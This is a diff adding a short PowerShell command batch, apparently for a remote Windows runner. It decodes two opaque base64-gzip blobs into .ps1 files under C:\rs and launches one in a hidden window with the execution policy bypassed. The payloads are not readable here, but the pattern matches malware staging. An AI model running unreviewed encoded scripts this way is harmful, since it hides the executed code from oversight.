@@ -1,0 +1,13 @@
+bez-zrzutu
+limit 90
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\zb.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICGZ4N2sCA3piLnBzMQCdklFv0zAQx9/zKY4oJa3Ai8ojVZFQN4SmsU0qDzxUmhz7krhJfMFxKN3gu3NJVpENwQMvF8e++9/v/nYjnaznkX0dOcwWQXThHLn3yhuyt7yDDq3Cdbwh643tMA4ivQ43b3eu3UU2DHLjQWxg3Ehli5ChVwWIr0DO5MbCm3cvl/ADbjovrruqCkw2fzH/jK0Xt9IXEOnF4gH+lDmQK71DBKk1CKHRS9VnQ8/5XHQFqtaQKKjLytgSkksII72zpPGuJt1V2IYQ/lZ/djIVcpSSouY4Ydmlnan0oDisQkguIPlyDgVWDbrHj/A8E1C6h+T6wxWH8z5cfuzDdtICfp5M42FUgaqkzvd+iWwyJw+5gklehdJyhuY0hCl9/z/y8YKVAsUW6bG2ohzEklUzcrX063hWwKyNV4MAtMqZxrfJUC3GIc7qfXsyd4sVKi+23hmbw33aaTpIe+STTyjbzqG4SfecwRszeICwcZTzW6IDhPAKoruzDXXW87h845F0OaMqfkXS2Bbi3qyYL/7fJGI09T+B+lo6HNnOp0B/QaLS0oDUfIehkyMrvhl/8vcpxWMrcSUZcMmSvwCWU5ReSQMAAA==')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\zb.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\zb.ps1').Length
+XX
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\bieg-reszta3.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICIbON2sCA3RtcC5rOHZ3NWNhSVNGAI2Qz24TMRCH7/sUo2jFglRvCMegIEEoUoREqzYSlwg0651snHht4/F2u9v0xhtxBIkD6vPwCnjTSlT8Edzs8fcbff59//xVljCfrjwnKZmL6XwxyyZZsm6MDMoaWD5Mi6N0fZRWj64goqMDu0qL0VM4o9pekFgEqiGL81NvK4/1Swy4OqOq0RioPHcoCZbEYSWtWasq37I1GYhX1scHcfwcHv++yrMIQ8Tdruwif0ay8Uy/BEez2QzSAtJ1FDLuEpzGrvWq2gQYNoCQ90Z5q0xpW87vVALHIIgK0gqePHswgT283ZAncVJsSQa4gvQ9CGNDjUFuIHs3nWZwDdeJsy153pDWUeQymg1lnVqtZAcvOofM0VNpuq121Re54wnwZAI2iigzlhqbksat4L4rdlbwDs1BOFkesOHI4zvdMUs0omycVjsMXc6O5OCe5dlf8X9DHce2hS1l34X/pSPLvezJKPoZKZQBxUC1C4rKP+c/NOjRBGXu5Vp23z5pQxAXxu8r2g8qaDrYKb2zNe57LA9zrTggDLebj3sOHm++7NexXs5rQm48gbMlbilLRq9P3iyO56PkB3U8UovaAgAA')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\bieg-reszta3.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\bieg-reszta3.ps1').Length
+XX
+ps <<XX
+Remove-Item C:\rs\out-reszta3.txt -ErrorAction Ignore; Start-Process cmd -WindowStyle Hidden -ArgumentList '/c powershell -NoProfile -ExecutionPolicy Bypass -File C:\rs\bieg-reszta3.ps1 > C:\rs\out-reszta3.txt 2>&1'; 'ruszylo'
+XX
